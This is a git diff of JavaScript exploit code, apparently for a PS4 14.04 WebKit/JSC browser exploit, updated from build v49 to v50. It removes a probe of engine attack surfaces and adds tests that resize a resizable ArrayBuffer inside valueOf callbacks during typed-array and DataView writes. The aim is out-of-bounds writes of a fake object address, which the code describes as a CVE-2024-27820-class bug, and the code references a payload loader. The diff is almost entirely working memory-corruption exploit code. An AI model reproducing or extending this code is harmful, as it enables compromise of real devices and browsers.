@@ -443,155 +443,122 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- CAPABILITY PROBE (v49) ---
-    // All neuter UAF paths are dead (isDetached checks everywhere).
-    // Probe for new attack surfaces: JIT, DOM events, DataView after neuter, etc.
+    // --- RESIZABLE AB EXPLOIT (v50) ---
+    // v49: Resizable ArrayBuffer SUPPORTED! resize() works!
+    // If we resize INSIDE valueOf during TA/DV write, JSC may not re-check bounds.
+    // The write targets memory beyond current byteLength but within maxByteLength.
+    // This is CVE-2024-27820 class (resize-during-callback).
 
-    // 1. DataView read after neuter
-    logger.info('=== 1. DataView after neuter ===');
-    var dvAb = new ArrayBuffer(64);
-    var dvView = new DataView(dvAb);
-    dvView.setUint32(0, 0xAAAAAAAA, true);
-    dvView.setUint32(4, 0xBBBBBBBB, true);
-    window.postMessage(null, '*', [dvAb]);
-    logger.info('dvAb.byteLength=' + dvAb.byteLength);
-    try {
-      var dvVal = dvView.getUint32(0, true);
-      logger.info('DV READ OK: 0x' + (dvVal>>>0).toString(16));
-    } catch(e) {
-      logger.info('DV read threw: ' + e.message);
-    }
-    try {
-      dvView.setUint32(0, 0xCCCCCCCC, true);
-      logger.info('DV WRITE OK');
-    } catch(e) {
-      logger.info('DV write threw: ' + e.message);
-    }
+    logger.info('=== Test 1: TA length after resize ===');
+    var rab1 = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var ta1 = new Uint32Array(rab1);
+    logger.info('before: ta1.length=' + ta1.length + ' rab1.byteLength=' + rab1.byteLength);
+    rab1.resize(64);
+    logger.info('after resize(64): ta1.length=' + ta1.length + ' rab1.byteLength=' + rab1.byteLength);
+    rab1.resize(256);
 
-    // 2. DOMNodeRemoved (synchronous mutation event)
-    logger.info('=== 2. DOM mutation events ===');
-    var testParent = document.createElement('div');
-    var testChild = document.createElement('span');
-    testParent.appendChild(testChild);
-    document.body.appendChild(testParent);
-    var removedFired = false;
-    testParent.addEventListener('DOMNodeRemoved', function() { removedFired = true; });
-    testParent.removeChild(testChild);
-    logger.info('DOMNodeRemoved=' + removedFired);
-    var insertFired = false;
-    testParent.addEventListener('DOMNodeInserted', function() { insertFired = true; });
-    testParent.appendChild(document.createElement('b'));
-    logger.info('DOMNodeInserted=' + insertFired);
-    document.body.removeChild(testParent);
+    // Test 1b: Fixed-length TA on resizable AB
+    var rab1b = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var ta1b = new Uint32Array(rab1b, 0, 64);
+    logger.info('fixed TA: len=' + ta1b.length);
+    rab1b.resize(64);
+    logger.info('after resize(64): fixed TA len=' + ta1b.length);
+    try { var v1b = ta1b[32]; logger.info('ta1b[32]=' + v1b); } catch(e) { logger.info('ta1b[32] err: ' + e.message); }
+    rab1b.resize(256);
 
-    // 3. JIT bounds check test
-    logger.info('=== 3. JIT test ===');
-    function jitHot(arr, idx) { return arr[idx]; }
-    var jitArr = [1.1, 2.2, 3.3, 4.4, 5.5];
-    for (var ji = 0; ji < 200000; ji++) jitHot(jitArr, ji % 5);
-    var jitOob = jitHot(jitArr, 10);
-    logger.info('jitOob=' + jitOob + ' type=' + typeof jitOob);
-    var jitOob2 = jitHot(jitArr, -1);
-    logger.info('jitOob2=' + jitOob2 + ' type=' + typeof jitOob2);
-    var jitArr2 = [1.1, 2.2, 3.3];
-    var jitDiff = jitHot(jitArr2, 0);
-    logger.info('jitDiffArr=' + jitDiff + ' type=' + typeof jitDiff);
+    // === Test 2: valueOf resize during TA write ===
+    logger.info('=== Test 2: valueOf resize TA write ===');
+    var rab2 = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var ta2 = new Uint32Array(rab2);
+    for (var i = 0; i < 64; i++) ta2[i] = 0xBB000000 + i;
+    logger.info('ta2[48] before=0x' + (ta2[48]>>>0).toString(16));
 
-    // 4. SharedArrayBuffer
-    logger.info('=== 4. Capabilities ===');
-    logger.info('SharedArrayBuffer=' + (typeof SharedArrayBuffer));
-    logger.info('Atomics=' + (typeof Atomics));
-    logger.info('WeakRef=' + (typeof WeakRef));
-    logger.info('FinalizationRegistry=' + (typeof FinalizationRegistry));
-    logger.info('WebAssembly=' + (typeof WebAssembly));
-    logger.info('eval=' + (typeof eval));
-    try { eval('1+1'); logger.info('eval works=true'); } catch(e) { logger.info('eval works=false: ' + e.message); }
-    try {
-      var f = new Function('return 42');
-      logger.info('Function ctor=' + f());
-    } catch(e) {
-      logger.info('Function ctor err: ' + e.message);
-    }
-
-    // 5. RegExp internals
-    logger.info('=== 5. RegExp ===');
-    try {
-      var re = /(.)\1{1000000}/;
-      logger.info('large regex OK');
-      var reResult = re.test('a'.repeat(1000001));
-      logger.info('large regex test=' + reResult);
-    } catch(e) {
-      logger.info('large regex err: ' + e.message);
-    }
-
-    // 6. Resizable ArrayBuffer
-    logger.info('=== 6. Resizable AB ===');
-    try {
-      var rab = new ArrayBuffer(64, { maxByteLength: 256 });
-      logger.info('resizable AB: byteLength=' + rab.byteLength + ' max=' + rab.maxByteLength);
-      rab.resize(128);
-      logger.info('resized to 128');
-    } catch(e) {
-      logger.info('resizable AB: ' + e.message);
-    }
-
-    // 7. ArrayBuffer.transfer
-    logger.info('=== 7. AB.transfer ===');
-    var xferAb = new ArrayBuffer(64);
-    logger.info('AB.transfer=' + (typeof xferAb.transfer));
-    logger.info('AB.transferToFixedLength=' + (typeof xferAb.transferToFixedLength));
-    if (typeof xferAb.transfer === 'function') {
-      try {
-        var xfer2 = xferAb.transfer(128);
-        logger.info('transfer OK: old=' + xferAb.byteLength + ' new=' + xfer2.byteLength);
-      } catch(e) {
-        logger.info('transfer err: ' + e.message);
+    var resized2 = false;
+    var evil2 = {
+      valueOf: function() {
+        rab2.resize(64);
+        resized2 = true;
+        return 0x41414141;
       }
-    }
+    };
 
-    // 8. String.prototype.replace callback during regex
-    logger.info('=== 8. String replace callback ===');
-    var replCalls = 0;
-    'aaaa'.replace(/a/g, function() { replCalls++; return 'b'; });
-    logger.info('replace calls=' + replCalls);
-
-    // 9. Intl APIs
-    logger.info('=== 9. Intl ===');
-    logger.info('Intl=' + (typeof Intl));
-    logger.info('Intl.Collator=' + (typeof (Intl && Intl.Collator)));
-    logger.info('Intl.Segmenter=' + (typeof (Intl && Intl.Segmenter)));
-
-    // 10. Iterator helpers
-    logger.info('=== 10. Misc ===');
-    logger.info('Symbol.species=' + (typeof Symbol.species));
-    logger.info('Array.isArray(new Proxy([],{}))=' + Array.isArray(new Proxy([], {})));
+    var write2ok = false;
     try {
-      var ta99 = new Uint8Array(8);
-      var sliced = ta99.slice(0);
-      logger.info('TA.slice species=' + (sliced.constructor === Uint8Array));
+      ta2[48] = evil2;
+      write2ok = true;
     } catch(e) {
-      logger.info('TA.slice err: ' + e.message);
+      logger.info('ta2[48] write err: ' + e.message);
     }
+    logger.info('write2ok=' + write2ok + ' resized=' + resized2);
+    logger.info('rab2.byteLength=' + rab2.byteLength + ' ta2.length=' + ta2.length);
 
-    // 11. @@species TypedArray subclass confusion
-    logger.info('=== 11. @@species test ===');
+    rab2.resize(256);
+    var check2 = new Uint32Array(rab2);
+    logger.info('after re-expand: check2[48]=0x' + (check2[48]>>>0).toString(16));
+    logger.info('check2[47]=0x' + (check2[47]>>>0).toString(16));
+
+    // === Test 3: DataView setValue + resize ===
+    logger.info('=== Test 3: DataView + resize ===');
+    var rab3 = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var dv3 = new DataView(rab3);
+    dv3.setUint32(200, 0xEEEEEEEE, true);
+
+    var evil3 = {
+      valueOf: function() {
+        rab3.resize(64);
+        return 0x42424242;
+      }
+    };
+
+    var write3ok = false;
     try {
-      var origSpecies = Uint32Array[Symbol.species];
-      logger.info('Uint32Array.species=' + origSpecies);
-      Object.defineProperty(Uint32Array, Symbol.species, {
-        get: function() { return Float64Array; }
-      });
-      var src11 = new Uint32Array([1, 2, 3, 4]);
-      var mapped = src11.map(function(x) { return x; });
-      logger.info('species map type=' + mapped.constructor.name + ' len=' + mapped.length);
-      logger.info('mapped[0]=' + mapped[0] + ' bytes=' + mapped.byteLength);
-      // Restore
-      Object.defineProperty(Uint32Array, Symbol.species, { get: function() { return Uint32Array; } });
+      dv3.setUint32(200, evil3, true);
+      write3ok = true;
     } catch(e) {
-      logger.info('species err: ' + e.message);
+      logger.info('dv3 write err: ' + e.message);
     }
+    logger.info('dv3 write3ok=' + write3ok);
+    logger.info('rab3.byteLength=' + rab3.byteLength);
 
-    throw new Error('v49 capability probe complete');
+    rab3.resize(256);
+    var check3 = new DataView(rab3);
+    logger.info('after re-expand: dv3[200]=0x' + (check3.getUint32(200, true)>>>0).toString(16));
+
+    // === Test 4: Float64Array valueOf resize for 8-byte control ===
+    logger.info('=== Test 4: Float64 valueOf resize ===');
+    var rab4 = new ArrayBuffer(256, { maxByteLength: 1024 });
+    var f64_4 = new Float64Array(rab4);
+    for (var i4 = 0; i4 < 32; i4++) f64_4[i4] = 100.0 + i4;
+
+    var fake_buf = new ArrayBuffer(8);
+    var fake_f64 = new Float64Array(fake_buf);
+    var fake_u32 = new Uint32Array(fake_buf);
+    fake_u32[0] = fake_addr.lo;
+    fake_u32[1] = fake_addr.hi;
+    var FAKE_FLOAT = fake_f64[0];
+
+    var evil4 = {
+      valueOf: function() {
+        rab4.resize(64);
+        return FAKE_FLOAT;
+      }
+    };
+
+    var write4ok = false;
+    try {
+      f64_4[16] = evil4;
+      write4ok = true;
+    } catch(e) {
+      logger.info('f64 write err: ' + e.message);
+    }
+    logger.info('f64 write4ok=' + write4ok);
+
+    rab4.resize(256);
+    var check4u = new Uint32Array(rab4);
+    logger.info('after re-expand: [32]=0x' + (check4u[32]>>>0).toString(16) + ' [33]=0x' + (check4u[33]>>>0).toString(16));
+    logger.info('expected fake_addr: lo=0x' + fake_addr.lo.toString(16) + ' hi=0x' + fake_addr.hi.toString(16));
+
+    throw new Error('v50 resizable AB exploit test complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
@@ -1612,7 +1579,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v49 ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v50 ===');
 
   try {
     version.init();
